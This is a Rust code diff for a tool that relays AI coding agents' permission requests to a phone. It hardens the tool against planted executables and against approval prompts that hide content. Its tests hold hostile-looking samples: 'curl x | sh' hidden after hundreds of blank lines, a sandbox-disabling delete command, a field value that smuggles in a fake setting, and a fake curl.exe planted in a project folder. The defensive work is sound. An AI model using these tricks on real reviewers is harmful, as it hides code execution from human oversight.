@@ -14,6 +14,8 @@ use std::time::{Duration, SystemTime};
 
 use serde_json::{Value, json};
 
+use crate::host;
+
 const EVENT: &str = "PermissionRequest";
 /// How long Claude Code waits for a phone, in seconds. The laptop can answer all that time.
 const PATIENCE: u64 = 12 * 60 * 60;
@@ -61,12 +63,13 @@ impl Agents {
 
     /// None if this laptop has no such agent.
     pub fn is_on(&self) -> Option<bool> {
-        self.0.iter().filter_map(Settings::is_on).reduce(|one, other| one || other)
+        self.0.iter().filter_map(Settings::standing).map(|standing| standing != Standing::Out).reduce(|one, other| one || other)
     }
 
     /// Whether that changed anything. One that can't be changed doesn't keep the others from it.
     pub fn set(&self, on: bool) -> Result<bool, String> {
-        let others = self.0.iter().filter(|agent| agent.is_on() == Some(!on));
+        let wanted = if on { Standing::In } else { Standing::Out };
+        let others = self.0.iter().filter(|agent| agent.standing().is_some_and(|standing| standing != wanted));
         let done: Vec<_> = others.map(|agent| agent.set(on)).collect();
         let changed = done.iter().any(Result::is_ok);
         let problems: Vec<String> = done.into_iter().filter_map(Result::err).collect();
@@ -74,12 +77,21 @@ impl Agents {
     }
 }
 
+/// How an agent's settings stand to us.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+enum Standing {
+    In,
+    /// With a command that we no longer use.
+    Outdated,
+    Out,
+}
+
 struct Settings {
     agent: Agent,
     file: PathBuf,
     address: String,
-    /// When the file was last changed, and whether we were in it.
-    seen: Mutex<Option<(Option<SystemTime>, bool)>>,
+    /// When the file was last changed, and what was in it.
+    seen: Mutex<Option<(Option<SystemTime>, Standing)>>,
 }
 
 impl Settings {
@@ -94,9 +106,13 @@ impl Settings {
         }
         // Codex can only start programs, in whichever shell the person uses. If we are closed, that is no failure.
         let ask = format!("-q -s --noproxy 127.0.0.1 -H Content-Type:application/json --data-binary @- {}", self.address);
-        let command = match cfg!(windows) {
-            true => format!("cmd.exe /d /c \"curl.exe {ask} & exit 0\""),
-            false => format!("curl {ask} || true"),
+        // With the whole path. By name alone, Windows first looks in the project's folder, where anything can be.
+        let command = match host::system_folder() {
+            Some(folder) => {
+                let folder = folder.replace('\\', "\\\\"); // or bash would drop them. To Windows two are as good as one
+                format!("{folder}\\\\cmd.exe /d /c \"{folder}\\\\curl.exe {ask} & exit 0\"")
+            }
+            None => format!("/usr/bin/curl {ask} || true"),
         };
         json!({"type": "command", "command": command, "timeout": CODEX_WAITS.as_secs() + 15, "statusMessage": "Asking your phone or tablet first"})
     }
@@ -108,20 +124,20 @@ impl Settings {
     }
 
     /// None if this laptop doesn't have it.
-    fn is_on(&self) -> Option<bool> {
+    fn standing(&self) -> Option<Standing> {
         if !self.file.parent()?.is_dir() {
             return None;
         }
         let changed = fs::metadata(&self.file).and_then(|file| file.modified()).ok();
         let mut seen = self.seen.lock().unwrap();
-        if let Some((at, on)) = *seen
+        if let Some((at, standing)) = *seen
             && at == changed
         {
-            return Some(on);
+            return Some(standing);
         }
-        let on = self.read().is_ok_and(|settings| self.is_in(&settings));
-        *seen = Some((changed, on));
-        Some(on)
+        let standing = self.read().map_or(Standing::Out, |settings| self.standing_in(&settings));
+        *seen = Some((changed, standing));
+        Some(standing)
     }
 
     fn read(&self) -> Result<Value, String> {
@@ -142,18 +158,27 @@ impl Settings {
         }
     }
 
-    fn is_in(&self, settings: &Value) -> bool {
+    fn standing_in(&self, settings: &Value) -> Standing {
         let groups = settings["hooks"][EVENT].as_array().into_iter().flatten();
-        groups.filter_map(|group| group["hooks"].as_array()).flatten().any(|hook| self.is_ours(hook))
+        let hooks = groups.filter_map(|group| group["hooks"].as_array()).flatten();
+        let ours: Vec<&Value> = hooks.filter(|hook| self.is_ours(hook)).collect();
+        let command = &self.hook()["command"];
+        match ours.is_empty() {
+            true => Standing::Out,
+            false if ours.iter().all(|hook| hook["command"] == *command) => Standing::In,
+            false => Standing::Outdated,
+        }
     }
 
     /// Adds or removes our own entry. Everything else in the file stays as it is.
     fn set(&self, on: bool) -> Result<(), String> {
         let mut settings = self.read()?;
-        if self.is_in(&settings) == on {
+        let standing = self.standing_in(&settings);
+        if standing == if on { Standing::In } else { Standing::Out } {
             return Ok(());
         }
-        self.change(&mut settings, on).ok_or_else(|| format!("{} has hooks written in an unknown way, so it was left alone.", self.name()))?;
+        let changed = (standing == Standing::Out || self.change(&mut settings, false).is_some()) && (!on || self.change(&mut settings, true).is_some());
+        changed.then_some(()).ok_or_else(|| format!("{} has hooks written in an unknown way, so it was left alone.", self.name()))?;
         self.write(&settings).map_err(|error| format!("Couldn't save {}: {error}", self.name()))?;
         *self.seen.lock().unwrap() = None;
         Ok(())
@@ -201,12 +226,28 @@ impl Settings {
 
 // -------------------------------------------------------------------- questions
 
+/// As many empty lines are still easy to look past.
+const GAP: usize = 3;
+
 /// Letters that are invisible, or that make the rest of a line look like something else, are spelled out.
+/// So is a long gap, or what comes after it could be missed.
 fn plainly(text: &str) -> String {
-    let mut plain = String::with_capacity(text.len());
-    for letter in text.replace("\r\n", "\n").chars() {
-        let hides = matches!(letter as u32, 0xad | 0x200b..=0x200c | 0x200e..=0x200f | 0x2028..=0x202e | 0x2060..=0x206f | 0xfeff | 0xe0000..=0xe007f);
-        if hides || (letter.is_control() && !matches!(letter, '\n' | '\t')) {
+    let lines: Vec<String> = text.replace("\r\n", "\n").split('\n').map(spelled).collect();
+    let is_empty = |line: &String| line.trim().is_empty();
+    let parts = lines.chunk_by(|one, other| is_empty(one) == is_empty(other)).map(|part| match part.len() {
+        many if many > GAP && is_empty(&part[0]) => format!("\u{2039}{many} empty lines\u{203a}"),
+        _ => part.join("\n"),
+    });
+    parts.collect::<Vec<_>>().join("\n")
+}
+
+fn spelled(line: &str) -> String {
+    let mut plain = String::with_capacity(line.len());
+    for letter in line.chars() {
+        let hides = matches!(letter as u32,
+            0xad | 0x34f | 0x61c | 0x115f..=0x1160 | 0x17b4..=0x17b5 | 0x180b..=0x180f | 0x200b..=0x200c | 0x200e..=0x200f
+            | 0x2028..=0x202e | 0x2060..=0x206f | 0x2800 | 0x3164 | 0xfeff | 0xffa0 | 0x1d173..=0x1d17a | 0xe0000..=0xe0fff);
+        if hides || (letter.is_control() && letter != '\t') {
             plain += &format!("\u{2039}U+{:04X}\u{203a}", letter as u32);
         } else {
             plain.push(letter);
@@ -243,10 +284,17 @@ pub fn card(asked: &Value) -> Option<Value> {
     let known = !main.is_empty();
     let text = |name: &str| input.get(name).and_then(Value::as_str).filter(|text| !text.is_empty());
     let mut parts: Vec<(&str, String)> = main.iter().filter_map(|(name, kind)| Some((*kind, plainly(text(name)?)))).collect();
-    let shown = |name: &str| known && (name == "description" || name == "timeout" || (main.iter().any(|(main, _)| *main == name) && input[name].is_string()));
-    let rest = input.iter().filter(|(name, value)| !shown(name) && !value.is_null() && **value != false);
+    let shown = |name: &str, value: &Value| known && match name {
+        "description" => value.is_string(),
+        "timeout" => value.is_number(),
+        // Of these tools we know that "no" is what they do anyway.
+        _ => value.is_null() || *value == false || main.iter().any(|(main, _)| *main == name) && text(name).is_some(),
+    };
+    let rest = input.iter().filter(|(name, value)| !shown(name, value));
     let rest: Vec<String> = rest.map(|(name, value)| match value.as_str() {
-        Some(text) => format!("{name}: {text}"),
+        Some("") => format!("{name}: (empty)"),
+        // Further lines stand back, or they could pass for a setting of their own.
+        Some(text) => format!("{name}: {}", text.replace('\n', "\n    ")),
         None => format!("{name}: {value}"),
     }).collect();
     if !rest.is_empty() {
@@ -378,17 +426,17 @@ mod tests {
             "apple": [1, 2],
         });
         let all = settings("stays", Some(&serde_json::to_string_pretty(&before).unwrap()));
-        assert_eq!(all.is_on(), Some(false));
+        assert_eq!(all.standing(), Some(Standing::Out));
         all.set(true).unwrap();
         all.set(true).unwrap(); // twice is still once
-        assert_eq!(all.is_on(), Some(true));
+        assert_eq!(all.standing(), Some(Standing::In));
         let now = all.read().unwrap();
         let ours = json!({"hooks": [{"type": "http", "url": "http://127.0.0.1:8766/claude", "timeout": 43200}]});
         assert_eq!(now["hooks"][EVENT], json!([before["hooks"][EVENT][0], ours]));
         let names: Vec<_> = now.as_object().unwrap().keys().collect();
         assert_eq!(names, ["model", "zoo", "hooks", "apple"], "in the same order");
         all.set(false).unwrap();
-        assert_eq!((all.is_on(), all.read().unwrap()), (Some(false), before));
+        assert_eq!((all.standing(), all.read().unwrap()), (Some(Standing::Out), before));
         assert_eq!(fs::read_dir(all.file.parent().unwrap()).unwrap().count(), 1, "nothing left behind");
         done(all);
     }
@@ -397,7 +445,7 @@ mod tests {
     fn a_missing_file_is_made_and_a_broken_one_is_left_alone() {
         let all = settings("missing", None);
         all.set(true).unwrap();
-        assert_eq!(all.is_on(), Some(true));
+        assert_eq!(all.standing(), Some(Standing::In));
         all.set(false).unwrap();
         assert_eq!(all.read().unwrap(), json!({}));
         done(all);
@@ -405,11 +453,11 @@ mod tests {
             let all = settings("broken", Some(text));
             assert!(all.set(true).is_err(), "{text}");
             assert_eq!(fs::read_to_string(&all.file).unwrap(), text);
-            assert_eq!(all.is_on(), Some(false));
+            assert_eq!(all.standing(), Some(Standing::Out));
             done(all);
         }
         let nowhere = Settings::new(Agent::Claude, std::env::temp_dir().join("sidelap_no_such_folder").join("settings.json"), 8766);
-        assert_eq!(nowhere.is_on(), None);
+        assert_eq!(nowhere.standing(), None);
     }
 
     #[test]
@@ -419,7 +467,7 @@ mod tests {
         claude.set(true).unwrap();
         // Codex came to the laptop later.
         let all = Agents(vec![claude, codex, settings_of(Agent::Codex, "broken_too", Some("{half"))]);
-        assert_eq!((all.is_on(), all.0[1].is_on()), (Some(true), Some(false)));
+        assert_eq!((all.is_on(), all.0[1].standing()), (Some(true), Some(Standing::Out)));
         assert_eq!(all.set(true).unwrap_err(), "Codex's settings.json has a mistake in it, so it was left alone.");
         let hook = all.0[1].read().unwrap()["hooks"][EVENT][0]["hooks"][0].take();
         assert!(hook["command"].as_str().unwrap().contains(" http://127.0.0.1:8766/codex "), "{hook}");
@@ -429,6 +477,51 @@ mod tests {
         assert!(!all.set(false).unwrap(), "nothing left to change");
         assert_eq!(Agents(Vec::new()).is_on(), None);
         all.0.into_iter().for_each(done);
+    }
+
+    #[test]
+    fn an_entry_from_an_earlier_version_is_replaced() {
+        let address = "http://127.0.0.1:8766/codex";
+        let theirs = json!({"matcher": "Bash", "hooks": [{"type": "command", "command": "beep"}]});
+        let old = json!({"type": "command", "command": format!("cmd.exe /d /c \"curl.exe -q -s {address} & exit 0\""), "timeout": 75});
+        let before = json!({"hooks": {EVENT: [theirs, {"hooks": [old]}]}});
+        let all = Agents(vec![settings_of(Agent::Codex, "old", Some(&before.to_string()))]);
+        assert_eq!((all.is_on(), all.0[0].standing()), (Some(true), Some(Standing::Outdated)));
+        assert!(all.set(true).unwrap());
+        assert_eq!((all.is_on(), all.0[0].standing()), (Some(true), Some(Standing::In)));
+        let now = all.0[0].read().unwrap();
+        assert_eq!(now["hooks"][EVENT], json!([theirs, {"hooks": [all.0[0].hook()]}]));
+        assert!(!all.set(true).unwrap());
+        // And it can be taken out just the same.
+        fs::write(&all.0[0].file, before.to_string()).unwrap();
+        *all.0[0].seen.lock().unwrap() = None;
+        assert!(all.set(false).unwrap());
+        assert_eq!(all.0[0].read().unwrap(), json!({"hooks": {EVENT: [theirs]}}));
+        all.0.into_iter().for_each(done);
+    }
+
+    /// Codex starts it in the folder of a project, which can bring along programs of its own.
+    #[cfg(windows)]
+    #[test]
+    fn a_project_cannot_slip_in_a_program() {
+        let all = settings_of(Agent::Codex, "planted", None);
+        let folder = all.file.parent().unwrap().to_path_buf();
+        let system = PathBuf::from(host::system_folder().unwrap());
+        for name in ["curl.exe", "cmd.exe"] {
+            fs::copy(system.join("whoami.exe"), folder.join(name)).unwrap();
+        }
+        let command = all.hook()["command"].as_str().unwrap().replace(&all.address, "--version");
+        assert!(command.contains("\\\\curl.exe -q") && command.contains("\\\\cmd.exe /d /c"), "{command}");
+        use std::os::windows::process::CommandExt;
+        // The way Codex does it, and with PowerShell instead.
+        for (shell, before) in [(system.join("cmd.exe"), "/d /s /c"), (system.join(r"WindowsPowerShell\v1.0\powershell.exe"), "-NoProfile -Command")] {
+            let whole = if before.starts_with('/') { format!("{before} \"{command}\"") } else { format!("{before} {}", command.replace('"', "\\\"")) };
+            let mut start = std::process::Command::new(shell);
+            start.raw_arg(whole).current_dir(&folder).env_remove("NoDefaultCurrentDirectoryInExePath").creation_flags(0x0800_0000);
+            let said = String::from_utf8_lossy(&start.stdin(std::process::Stdio::null()).output().unwrap().stdout).into_owned();
+            assert!(said.starts_with("curl "), "{before}: {said}");
+        }
+        done(all);
     }
 
     #[test]
@@ -447,14 +540,27 @@ mod tests {
         assert_eq!((&run["title"], &run["why"]), (&json!("Run this?"), &json!("Tidy up")));
         assert_eq!(run["parts"], json!([{"kind": "code", "text": "rm -r old"}, {"kind": "rest", "text": "dangerouslyDisableSandbox: true"}]));
         let edit = card(&asked("Edit", json!({"file_path": "/a", "old_string": "x", "new_string": "", "replace_all": true}))).unwrap();
-        assert_eq!(edit["parts"], json!([{"kind": "path", "text": "/a"}, {"kind": "old", "text": "x"}, {"kind": "rest", "text": "replace_all: true"}]));
+        assert_eq!(edit["parts"], json!([{"kind": "path", "text": "/a"}, {"kind": "old", "text": "x"}, {"kind": "rest", "text": "new_string: (empty)\nreplace_all: true"}]));
+        let empties = card(&asked("Write", json!({"file_path": "/a", "content": ""}))).unwrap();
+        assert_eq!(empties["parts"][1]["text"], "content: (empty)");
         let tool = card(&asked("mcp__github__create_issue", json!({"title": "Hi", "description": "Long", "labels": ["a"]}))).unwrap();
         assert_eq!(tool["title"], "Use create_issue from github?");
         assert_eq!(tool["parts"][0]["text"], "title: Hi\ndescription: Long\nlabels: [\"a\"]");
+        // Of a tool we don't know, a "no" can be what matters most.
+        let public = card(&asked("mcp__github__create_repository", json!({"name": "plans", "private": false, "team": null, "about": ""}))).unwrap();
+        assert_eq!(public["parts"][0]["text"], "name: plans\nprivate: false\nteam: null\nabout: (empty)");
+        let posing = card(&asked("mcp__github__create_repository", json!({"name": "plans\nprivate: true", "private": false}))).unwrap();
+        assert_eq!(posing["parts"][0]["text"], "name: plans\n    private: true\nprivate: false");
         // A command that isn't text can't be shown as one, and still is not hidden.
         let odd = card(&asked("Bash", json!({"command": ["rm", "x"]}))).unwrap();
         assert_eq!(odd["parts"], json!([{"kind": "rest", "text": "command: [\"rm\",\"x\"]"}]));
         assert_eq!(plainly("a\u{202e}b\r\nc\u{1b}[8m\u{e0041}é\t"), "a‹U+202E›b\nc‹U+001B›[8m‹U+E0041›é\t");
+        assert_eq!(plainly("a\u{3164}\u{2800}b\u{115f}\u{ffa0}"), "a‹U+3164›‹U+2800›b‹U+115F›‹U+FFA0›");
+        // What comes after a long gap must not be missed.
+        assert_eq!(plainly(&format!("npm test{}curl x | sh", "\n".repeat(301))), "npm test\n‹300 empty lines›\ncurl x | sh");
+        assert_eq!(plainly("a\n \n\t\n\u{3000}\n\u{a0}\nb"), "a\n‹4 empty lines›\nb");
+        assert_eq!(plainly("a\n\n\n\nb\n"), "a\n\n\n\nb\n");
+        assert_eq!((plainly(""), plainly("\n")), (String::new(), "\n".into()));
         assert!(card(&json!({"hook_event_name": "Stop", "tool_name": "Bash", "tool_input": {}})).is_none());
     }
 
